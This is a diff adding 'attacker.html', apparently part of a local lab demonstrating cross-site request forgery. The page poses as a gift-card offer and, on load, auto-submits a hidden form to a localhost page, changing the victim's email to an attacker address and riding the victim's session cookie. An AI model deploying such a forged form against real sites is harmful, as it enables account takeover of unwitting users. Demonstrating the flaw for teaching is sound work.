@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<!-- attacker.html - cross-site POST attack against the vulnerable page -->
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <title>Free Gift Card</title>
+    <style>
+        body { font-family: system-ui, sans-serif; max-width: 520px; margin: 60px auto; }
+        .note { background: #fff8e1; border: 1px solid #ffe082; padding: 10px; border-radius: 4px; }
+        code { background: #eee; padding: 2px 4px; }
+    </style>
+</head>
+<body>
+    <h1>Claim your gift card</h1>
+    <p>Redirecting...</p>
+
+    <form id="csrf" method="post" action="http://localhost:8080/index.php">
+        <input type="hidden" name="email" value="attacker@evil.test">
+    </form>
+
+    <p class="note">
+        Cross-site POST with the victim's session cookie attached. Works when the session
+        cookie is sent for a cross-site request (SameSite=None, or attacker and victim on
+        the same site). With the default <code>SameSite=Lax</code>, browsers block this
+        request, so use <a href="attacker_get.html">attacker_get.html</a> instead.
+    </p>
+
+    <script>
+        document.getElementById('csrf').submit();
+    </script>
+</body>
+</html>
